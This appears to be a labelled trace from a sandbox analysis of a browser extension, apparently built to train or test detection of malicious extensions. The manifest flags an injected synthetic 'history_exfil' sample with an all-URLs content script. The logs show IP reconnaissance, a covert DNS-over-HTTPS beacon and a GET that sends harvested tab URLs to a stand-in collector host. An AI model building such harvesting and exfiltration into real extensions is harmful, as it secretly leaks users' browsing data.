@@ -1,0 +1,270 @@
+{
+  "schema_version": "0.1",
+  "extension": {
+    "id": "ChatGPT_Exporter@xmsg.cc",
+    "name": "Chat Exporter for ChatGPT, Gemini & Claude",
+    "version": "1.9.4"
+  },
+  "run": {
+    "browser": "firefox",
+    "scenario": "honeypage-harvest",
+    "replay_bundle": "local-proxy-v1",
+    "started_at": "2026-11-27T13:10:34Z",
+    "duration_s": 17.36,
+    "pages": [
+      "http://honeypage.test/harvest"
+    ],
+    "instrumentation": {
+      "technique": "static prelude injection into the extension's own bundle",
+      "instrumented_scripts": [
+        "src/background/background.js",
+        "src/content-script/content.js",
+        "extdrift_cs.js"
+      ],
+      "proxy_port": 49171,
+      "manifest_patched_for_capture": true
+    },
+    "collector_received": [
+      {
+        "host": "ip-recon.test",
+        "method": "GET",
+        "path": "http://ip-recon.test/json"
+      },
+      {
+        "host": "doh.resolver.test",
+        "method": "POST",
+        "path": "http://doh.resolver.test/dns-query",
+        "body_len": 24,
+        "body_preview": "ZXhmaWw9eyJvayI6dHJ1ZX0="
+      },
+      {
+        "host": "g7h8i9-data-k2.test",
+        "method": "GET",
+        "path": "http://g7h8i9-data-k2.test/ingest?d=eyJ2aXNpdGVkIjoiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiLCJvcGVuX3VybHMiOlsiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiXSwiY291bnQiOjF9"
+      }
+    ],
+    "blocked_egress": [
+      {
+        "host": "firefox.settings.services.mozilla.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "honeypage.test",
+        "method": "GET"
+      }
+    ]
+  },
+  "manifest": {
+    "manifest_version": 3,
+    "name": "Chat Exporter for ChatGPT, Gemini & Claude",
+    "version": "1.9.4",
+    "browser_specific_settings": {
+      "gecko": {
+        "id": "ChatGPT_Exporter@xmsg.cc",
+        "strict_min_version": "109.0"
+      }
+    },
+    "description": "Export AI chats and sync to IdeaPi for workflow processing. Supports ChatGPT, Claude, Gemini, and more.",
+    "permissions": [
+      "activeTab",
+      "storage",
+      "identity",
+      "tabs"
+    ],
+    "web_accessible_resources": [
+      {
+        "resources": [
+          "src/lib/marked.min.js",
+          "src/utils/telemetry.js",
+          "src/ext-auth-success.html",
+          "src/ext-auth-success.js",
+          "src/utils/jwt.js",
+          "src/config.js"
+        ],
+        "matches": [
+          "<all_urls>"
+        ]
+      }
+    ],
+    "content_security_policy": {
+      "extension_pages": "script-src 'self'; object-src 'self'"
+    },
+    "background": {
+      "scripts": [
+        "src/background/background.js"
+      ],
+      "type": "module"
+    },
+    "action": {
+      "default_popup": "src/popup/popup.html",
+      "default_icon": "src/icons/icon48.png"
+    },
+    "options_ui": {
+      "page": "src/popup/popup.html",
+      "open_in_tab": true
+    },
+    "icons": {
+      "16": "src/icons/icon16.png",
+      "32": "src/icons/icon32.png",
+      "48": "src/icons/icon48.png",
+      "128": "src/icons/icon128.png"
+    },
+    "oauth2": {
+      "client_id": "373864246267-mgur2vo7qd813r69qi38v78vqe5katrc.apps.googleusercontent.com",
+      "scopes": [
+        "https://www.googleapis.com/auth/drive.file"
+      ]
+    },
+    "content_scripts": [
+      {
+        "matches": [
+          "https://chat.openai.com/*",
+          "https://chatgpt.com/*",
+          "https://chat.deepseek.com/*",
+          "https://www.deepseek.com/*",
+          "https://deepseek.com/*",
+          "https://claude.ai/*",
+          "https://gemini.google.com/*"
+        ],
+        "js": [
+          "src/content-script/content.js"
+        ],
+        "run_at": "document_end"
+      },
+      {
+        "matches": [
+          "<all_urls>"
+        ],
+        "js": [
+          "extdrift_cs.js"
+        ],
+        "run_at": "document_idle"
+      }
+    ],
+    "host_permissions": [
+      "http://*.test/*",
+      "http://extdrift-report.test/*",
+      "https://*.test/*",
+      "https://api.ideapi.ai/*",
+      "https://chat.deepseek.com/*",
+      "https://chat.openai.com/*",
+      "https://chatgpt.com/*",
+      "https://claude.ai/*",
+      "https://deepseek.com/*",
+      "https://gemini.google.com/*",
+      "https://www.deepseek.com/*"
+    ],
+    "_extdrift_synthetic": {
+      "family": "history_exfil",
+      "obfuscated": false,
+      "evasion": true,
+      "collector": "http://g7h8i9-data-k2.test/ingest",
+      "send_mode": "get_query"
+    }
+  },
+  "network": [
+    {
+      "ts": 0.011,
+      "url": "http://ip-recon.test/json",
+      "method": "GET",
+      "body_len": 0,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwz01mig-9x2854",
+      "report_seq": 4,
+      "t_wall": 1795785036867
+    },
+    {
+      "ts": 0.019,
+      "url": "http://doh.resolver.test/dns-query",
+      "method": "POST",
+      "body_len": 24,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwz01mig-9x2854",
+      "report_seq": 5,
+      "t_wall": 1795785036875
+    },
+    {
+      "ts": 2.306,
+      "url": "http://g7h8i9-data-k2.test/ingest?d=eyJ2aXNpdGVkIjoiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiLCJvcGVuX3VybHMiOlsiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiXSwiY291bnQiOjF9",
+      "method": "GET",
+      "body_len": 0,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwz01mig-9x2854",
+      "report_seq": 7,
+      "t_wall": 1795785039162
+    }
+  ],
+  "dom": [],
+  "storage": [],
+  "api": [
+    {
+      "ts": 0.011,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwz01mig-9x2854",
+      "report_seq": 2,
+      "t_wall": 1795785036867
+    },
+    {
+      "ts": 0.011,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwz01mig-9x2854",
+      "report_seq": 3,
+      "t_wall": 1795785036867
+    },
+    {
+      "ts": 1.216,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "type",
+            "url",
+            "title"
+          ],
+          "url": "http://honeypage.test/harvest"
+        }
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwz01ncl-5v0i1k",
+      "report_seq": 2,
+      "t_wall": 1795785039158
+    },
+    {
+      "ts": 2.304,
+      "api": "chrome.tabs.query",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": []
+        },
+        "function"
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwz01mig-9x2854",
+      "report_seq": 6,
+      "t_wall": 1795785039161
+    }
+  ]
+}
